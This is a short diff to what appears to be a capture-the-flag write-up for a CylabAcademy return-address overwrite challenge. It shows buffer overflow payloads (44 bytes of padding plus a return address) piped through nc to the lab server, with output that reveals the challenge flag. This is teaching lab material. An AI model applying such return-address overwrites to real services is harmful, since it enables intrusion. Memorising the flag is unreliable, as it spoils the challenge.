@@ -1,1 +1,12 @@
-$ python3 -c "import sys; sys.stdout.buffer.write(b'abcdefghijklmnopqrstuvwxyzabcdefghijklmnopqr\xf6\x91\x04\x08')" | ./vuln
+```
+┌──(starkiller㉿DESKTOP-16B2JLG)-[/mnt/c/Users/Thinkpad]
+└─$ printf 'AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\xe6\x91\x04\x08\n' | nc chatelaine.cylabacademy.net 47107
+Please enter your string: 
+Okay, time to return... Fingers Crossed... Jumping to 0x80491e6
+academy{addr3ss3s_ar3_3asy_fd13a9d2}
+┌──(starkiller㉿DESKTOP-16B2JLG)-[/mnt/c/Users/Thinkpad]
+└─$ python3 -c 'import sys; sys.stdout.buffer.write(b"A"*44 + b"\xe6\x91\x04\x08\n")' | nc chatelaine.cylabacademy.net 47107
+Please enter your string: 
+Okay, time to return... Fingers Crossed... Jumping to 0x80491e6
+academy{addr3ss3s_ar3_3asy_fd13a9d2}
+```
